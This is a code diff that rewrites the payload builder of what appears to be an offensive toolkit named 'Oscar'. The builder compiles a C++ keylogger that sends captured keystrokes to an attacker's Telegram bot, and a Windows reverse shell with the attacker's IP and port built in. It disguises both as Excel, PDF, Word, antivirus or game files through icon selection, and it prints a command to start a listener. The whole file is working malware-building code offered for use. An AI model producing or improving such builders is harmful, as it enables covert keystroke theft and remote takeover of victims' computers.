@@ -1,100 +1,282 @@
-#!/usr/local/bin/python3
+#!/usr/bin/env python3
 
-import subprocess
-import platform
+# Oscar payload builder.
+#
+# This rewrite fixes: wrong source paths (CPP-Payload/ never existed inthe repo), 
+# missing dist/ folder, unchecked compiler results (the old
+# code slept 13 seconds and declared victory), rc-files fed directly to
+# g++ (they must go through windres), and compiler errors hidden in log.log.
+
 import os
-import time
+import re
+import shutil
+import subprocess
+
+from colorama import Fore, Style
 from modules import banner
-from colorama import Fore, Back, Style
 
-def win_payload():
-    time.sleep(0.2)
-    banner.Oscar_Banner()
+# All paths resolved from the project root, so the builder works
+# no matter which directory it is started from.
+BASE_DIR = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+BUILD_DIR = os.path.join(BASE_DIR, "build")     # temp sources (gitignored)
+DIST_DIR = os.path.join(BASE_DIR, "dist")       # final payloads (gitignored)
+LOG_FILE = os.path.join(BASE_DIR, "log.log")    # compiler output
 
+KEYLOGGER_TEMPLATE = os.path.join(BASE_DIR, "Payloads", "windows", "keylogger", "C++", "keylog.cpp")
+REVSHELL_TEMPLATE = os.path.join(BASE_DIR, "Payloads", "windows", "reverse_shell", "C++", "shell.cpp")
+
+ICONS = {
+    "1": ("Excel", "icon/excel.ico"),
+    "2": ("PDF", "icon/pdf.ico"),
+    "3": ("VLC", "icon/vlc.ico"),
+    "4": ("Powerpoint", "icon/powerpoint.ico"),
+    "5": ("Word", "icon/word.ico"),
+    "6": ("Counter Strike", "icon/Counter-Strike.ico"),
+    "7": ("Adobe After Effects", "icon/Adobe-After-Effects.ico"),
+    "8": ("Adobe Photoshop", "icon/Adobe-Photoshop.ico"),
+    "9": ("Anti Virus", "icon/Anti-Virus.ico"),
+}
+
+
+# ------------------------------------------------------------------ helpers
+
+def _pause():
     try:
-        print(Back.BLACK + Fore.RED + " Please Enter Payloads Name > For example: Oscar\n" + Style.RESET_ALL)
-        get_payload_name = input(Fore.LIGHTWHITE_EX + " Oscar" + Fore.RED + " (Get Name Payloads)" + Fore.LIGHTWHITE_EX + " > ")
+        input(Fore.LIGHTMAGENTA_EX + "\n Back To The Menu ( Press Enter ... ) ")
+    except (EOFError, KeyboardInterrupt):
+        pass
 
-        time.sleep(0.2)
+
+def _ask(prompt):
+    return input(prompt).strip()
+
+
+def _valid_name(name):
+    #The payload name becomes a file name: keep it boring and safe.
+    return bool(re.fullmatch(r"[A-Za-z0-9][A-Za-z0-9_.-]*", name)) and ".." not in name
+
+
+def _valid_token(token):
+    return bool(token) and not any(c.isspace() for c in token)
+
+
+def _valid_chat_id(chat_id):
+    return bool(re.fullmatch(r"-?\d+", chat_id))   # channels start with -100...
+
+
+def _check_tools(required):
+    missing = [tool for tool in required if shutil.which(tool) is None]
+    if missing:
         banner.Oscar_Banner()
+        print(Fore.RED + "\n [-] Required tools not found on PATH: " + ", ".join(missing) + Style.RESET_ALL)
+        print(Fore.YELLOW + "     Install MinGW-w64 (g++ / windres) first, e.g. from https://winlibs.com")
+        _pause()
+        return False
+    return True
 
-        print(Back.BLACK + Fore.RED + " Please Enter Bot Token Telegram\n" + Style.RESET_ALL)
-        get_bot_token = input(Fore.LIGHTWHITE_EX + " Oscar" + Fore.RED + " (Get Bot Token)" + Fore.LIGHTWHITE_EX + " > ")
 
-        time.sleep(0.2)
+def _run(cmd):
+    #Run a build command, write stdout+stderr to log.log, return exit code.
+    with open(LOG_FILE, "w") as pylog:
+        result = subprocess.run(cmd, cwd=BASE_DIR, stdout=pylog, stderr=subprocess.STDOUT)
+    return result.returncode
+
+
+def _show_log_tail(max_lines=30):
+    #Show the tail of log.log so failures are visible, not hidden.
+    try:
+        with open(LOG_FILE, "r", errors="replace") as f:
+            lines = f.read().splitlines()
+    except OSError:
+        return
+    if lines:
+        print(Fore.RED + "\n --- compiler output (last lines) ---")
+        for line in lines[-max_lines:]:
+            print(line)
+        print("--- full output: log.log ---" + Style.RESET_ALL)
+
+
+def _render_template(template_path, replacements):
+    with open(template_path, "r", encoding="utf-8", errors="replace") as f:
+        src = f.read()
+    for old, new in replacements.items():
+        src = src.replace(old, new)
+    return src
+
+
+def _compile_icon(icon_choice):
+    #Compile resource.rc into an .o with windres. None = no icon.
+    if shutil.which("windres") is None:
+        print(Fore.LIGHTCYAN_EX + "\n [!] windres not found - the icon will be skipped." + Style.RESET_ALL)
+        return None
+    icon_path = os.path.join(BASE_DIR, ICONS[icon_choice][1]).replace("\\", "/")
+    if not os.path.isfile(icon_path):
+        print(Fore.LIGHTCYAN_EX + "\n [!] Icon file missing - the icon will be skipped." + Style.RESET_ALL)
+        return None
+    rc_path = os.path.join(BUILD_DIR, "resource.rc")
+    obj_path = os.path.join(BUILD_DIR, "resource.o")
+    with open(rc_path, "w") as rc_file:
+        rc_file.write(f'IDI_ICON1 ICON "{icon_path}"\n')
+    if _run(["windres", rc_path, "-O", "coff", "-o", obj_path]) != 0:
+        print(Fore.LIGHTCYAN_EX + "\n [!] Icon compilation failed - the icon will be skipped." + Style.RESET_ALL)
+        _show_log_tail()
+        return None
+    return obj_path
+
+
+def _choose_icon():
+    print(Fore.WHITE + "\n Please Enter The Icon Number\n")
+    for number, (label, _) in ICONS.items():
+        print(Fore.RED + " [" + number + "] " + Fore.WHITE + label)
+    print()
+    choice = _ask(Fore.LIGHTWHITE_EX + " Oscar" + Fore.RED + " (Get Icon Number)" + Fore.LIGHTWHITE_EX + " > ")
+    if choice in ICONS:
+        return choice
+    print(Fore.LIGHTCYAN_EX + " Please select one of the desired options" + Style.RESET_ALL)
+    return None
+
+
+def _report(out_path, exit_code, note=None, failure_hint=None):
+    #Check the real build result instead of sleeping and hoping.
+    if exit_code != 0 or not os.path.isfile(out_path):
         banner.Oscar_Banner()
+        print(Fore.RED + f"\n [-] Build FAILED (compiler exit code {exit_code})." + Style.RESET_ALL)
+        if failure_hint:
+            print(Fore.YELLOW + failure_hint)
+        _show_log_tail()
+        _pause()
+        return False
+    banner.Oscar_Banner()
+    print(Fore.LIGHTGREEN_EX + f"\n [+] Payload generated: {out_path}" + Style.RESET_ALL)
+    if note:
+        print(Fore.YELLOW + note)
+    _pause()
+    return True
 
-        print(Back.BLACK + Fore.RED + " Please Enter User Info (Chat ID)\n" + Style.RESET_ALL)
-        get_user_info = input(Fore.LIGHTWHITE_EX + " Oscar" + Fore.RED + " (Get User Info)" + Fore.LIGHTWHITE_EX + " > ")
 
-        time.sleep(0.2)
+# ------------------------------------------------------------------ builders
+
+def win_keylogger():
+    try:
         banner.Oscar_Banner()
-
-        with open("CPP-Payload/keylog.cpp", "r") as cpp_file:
-            payload_data = cpp_file.read()
-            payload_data = payload_data.replace("YOUR_TELEGRAM_BOT_TOKEN", f"{get_bot_token}")
-            payload_data = payload_data.replace("YOUR_CHAT_ID", f"{get_user_info}")
-
-        with open("CPP-Payload/temp_keylog.cpp", "w") as new_cpp_file:
-            new_cpp_file.write(payload_data)
-
-        print(Fore.WHITE + " Please Enter The Icon Name \n")
-        print(Fore.RED + "\n [1] " + Fore.WHITE + "Excel")
-        print(Fore.RED + " [2] " + Fore.WHITE + "PDF")
-        print(Fore.RED + " [3] " + Fore.WHITE + "VLC")
-        print(Fore.RED + " [4] " + Fore.WHITE + "Powerpoint")
-        print(Fore.RED + " [5] " + Fore.WHITE + "Word")
-        print(Fore.RED + " [6] " + Fore.WHITE + "Counter Strike")
-        print(Fore.RED + " [7] " + Fore.WHITE + "Adobe After Effects")
-        print(Fore.RED + " [8] " + Fore.WHITE + "Adobe Photoshop")
-        print(Fore.RED + " [9] " + Fore.WHITE + "Anti Virus\n")
-
-        icon_number = input(Fore.LIGHTWHITE_EX + " Oscar" + Fore.RED + " (Get Icon Number)" + Fore.LIGHTWHITE_EX + " > ")
-        icon_name = ""
-        if icon_number == "1":
-            icon_name = "icon/excel.ico"
-        elif icon_number == "2":
-            icon_name = "icon/pdf.ico"
-        elif icon_number == "3":
-            icon_name = "icon/vlc.ico"
-        elif icon_number == "4":
-            icon_name = "icon/powerpoint.ico"
-        elif icon_number == "5":
-            icon_name = "icon/word.ico"
-        elif icon_number == "6":
-            icon_name = "icon/Counter-Strike.ico"
-        elif icon_number == "7":
-            icon_name = "icon/Adobe-After-Effects.ico"
-        elif icon_number == "8":
-            icon_name = "icon/Adobe-Photoshop.ico"
-        elif icon_number == "9":
-            icon_name = "icon/Anti-Virus.ico"
-        else:
-            print(Fore.LIGHTCYAN_EX + " Please select one of the desired options" + Style.RESET_ALL)
-            input(Fore.LIGHTMAGENTA_EX + "\n Back To The Menu ( Press Enter ... ) ")
+        if not _check_tools(["g++"]):
+            return
+        if not os.path.isfile(KEYLOGGER_TEMPLATE):
+            print(Fore.RED + "\n [-] Keylogger template not found:\n     " + KEYLOGGER_TEMPLATE + Style.RESET_ALL)
+            _pause()
             return
 
-        with open("CPP-Payload/resource.rc", "w") as rc_file:
-            rc_file.write(f'IDI_ICON1 ICON "{icon_name}"\n')
+        get_payload_name = _ask(Fore.LIGHTWHITE_EX + " Oscar" + Fore.RED + " (Get Name Payloads)" + Fore.LIGHTWHITE_EX + " > ")
+        if not _valid_name(get_payload_name):
+            print(Fore.LIGHTCYAN_EX + " Please use a valid file name (A-Z a-z 0-9 _ - .)" + Style.RESET_ALL)
+            _pause()
+            return
 
-        compile_cmd = f"g++ -o dist/{get_payload_name}.exe CPP-Payload/temp_keylog.cpp CPP-Payload/resource.rc -mwindows -lcurl"
-        with open("log.log", "w") as pylog:
-            subprocess.run(compile_cmd, shell=True, stdout=pylog, stderr=pylog)
+        get_bot_token = _ask(Fore.LIGHTWHITE_EX + " Oscar" + Fore.RED + " (Get Bot Token)" + Fore.LIGHTWHITE_EX + " > ")
+        if not _valid_token(get_bot_token):
+            print(Fore.LIGHTCYAN_EX + " The bot token looks empty or contains spaces." + Style.RESET_ALL)
+            _pause()
+            return
 
-        time.sleep(3)
-        banner.Oscar_Banner()
+        get_user_info = _ask(Fore.LIGHTWHITE_EX + " Oscar" + Fore.RED + " (Get User Info)" + Fore.LIGHTWHITE_EX + " > ")
+        if not _valid_chat_id(get_user_info):
+            print(Fore.LIGHTCYAN_EX + " The chat id must be numeric (channels include the leading -)." + Style.RESET_ALL)
+            _pause()
+            return
 
-        print(Fore.LIGHTYELLOW_EX + " Please Wait ...")
-        print(Fore.LIGHTCYAN_EX + "\n The compilation process may take up to 1 minute ")
+        os.makedirs(BUILD_DIR, exist_ok=True)
+        os.makedirs(DIST_DIR, exist_ok=True)
 
-        time.sleep(10)  
+        payload_src = _render_template(KEYLOGGER_TEMPLATE, {
+            "YOUR_TELEGRAM_BOT_TOKEN": get_bot_token,
+            "YOUR_CHAT_ID": get_user_info,
+        })
+        src_path = os.path.join(BUILD_DIR, "temp_keylog.cpp")
+        with open(src_path, "w", encoding="utf-8") as f:
+            f.write(payload_src)
 
-        print(Fore.LIGHTMAGENTA_EX + f"\n Your Payload Generated In The /dist/{get_payload_name}.exe")
-        input(Fore.CYAN + "\n Back To The Menu ( Press Enter ... ) ")
+        icon_choice = _choose_icon()
+        resource_obj = _compile_icon(icon_choice) if icon_choice else None
+        icon_note = None
+        if icon_choice and resource_obj is None:
+            icon_note = " [i] Built without a custom icon (see the message above)."
 
+        out_path = os.path.join(DIST_DIR, get_payload_name + ".exe")
+        cmd = ["g++", "-O2", "-o", out_path, src_path]
+        if resource_obj:
+            cmd.append(resource_obj)
+        cmd += ["-mwindows", "-lcurl"]
+
+        print(Fore.LIGHTCYAN_EX + "\n [*] Compiling - this can take a minute ..." + Style.RESET_ALL)
+        exit_code = _run(cmd)
+        _report(out_path, exit_code, icon_note,
+                failure_hint="     Common causes: libcurl dev files missing (-lcurl),\n"
+                             "     or a 64/32-bit mismatch between g++ and the curl build.")
+
+    except (KeyboardInterrupt, EOFError):
+        print(Fore.RED + "\n [!] Cancelled." + Style.RESET_ALL)
+        _pause()
     except Exception as ex:
-        print(ex)
-        input("Press Enter to continue...")
+        print(Fore.RED + f"\n [-] Unexpected error: {ex}" + Style.RESET_ALL)
+        _show_log_tail()
+        _pause()
+
+
+def win_reverse_shell():
+    try:
+        banner.Oscar_Banner()
+        if not _check_tools(["g++"]):
+            return
+        if not os.path.isfile(REVSHELL_TEMPLATE):
+            print(Fore.RED + "\n [-] Reverse shell template not found:\n     " + REVSHELL_TEMPLATE + Style.RESET_ALL)
+            _pause()
+            return
+
+        name = _ask(Fore.LIGHTWHITE_EX + " Oscar" + Fore.RED + " (Get Name Payloads)" + Fore.LIGHTWHITE_EX + " > ")
+        if not _valid_name(name):
+            print(Fore.LIGHTCYAN_EX + " Please use a valid file name (A-Z a-z 0-9 _ - .)" + Style.RESET_ALL)
+            _pause()
+            return
+
+        lhost = _ask(Fore.LIGHTWHITE_EX + " Oscar" + Fore.RED + " (LHOST - your IP)" + Fore.LIGHTWHITE_EX + " > ")
+        if not _valid_token(lhost):
+            print(Fore.LIGHTCYAN_EX + " The address looks empty or contains spaces." + Style.RESET_ALL)
+            _pause()
+            return
+
+        lport = _ask(Fore.LIGHTWHITE_EX + " Oscar" + Fore.RED + " (LPORT - e.g. 4444)" + Fore.LIGHTWHITE_EX + " > ")
+        if not re.fullmatch(r"\d{1,5}", lport) or not 1 <= int(lport) <= 65535:
+            print(Fore.LIGHTCYAN_EX + " The port must be a number between 1 and 65535." + Style.RESET_ALL)
+            _pause()
+            return
+
+        os.makedirs(BUILD_DIR, exist_ok=True)
+        os.makedirs(DIST_DIR, exist_ok=True)
+
+        # LHOST/LPORT are baked in at compile time with -D flags, so the
+        # built .exe connects on its own with no arguments.
+        out_path = os.path.join(DIST_DIR, name + ".exe")
+        cmd = [
+            "g++", "-O2", "-static",
+            f'-DDEFAULT_LHOST="{lhost}"',
+            f"-DDEFAULT_LPORT={lport}",
+            "-o", out_path, REVSHELL_TEMPLATE,
+            "-mwindows", "-lws2_32",
+        ]
+
+        print(Fore.LIGHTCYAN_EX + "\n [*] Compiling ..." + Style.RESET_ALL)
+        exit_code = _run(cmd)
+        _report(out_path, exit_code,
+                note=f" [i] Start a listener first:  python Payloads/listeners/listener.py 0.0.0.0 {lport}")
+
+    except (KeyboardInterrupt, EOFError):
+        print(Fore.RED + "\n [!] Cancelled." + Style.RESET_ALL)
+        _pause()
+    except Exception as ex:
+        print(Fore.RED + f"\n [-] Unexpected error: {ex}" + Style.RESET_ALL)
+        _show_log_tail()
+        _pause()
+
 
 if __name__ == "__main__":
-    win_payload()
+    win_keylogger()
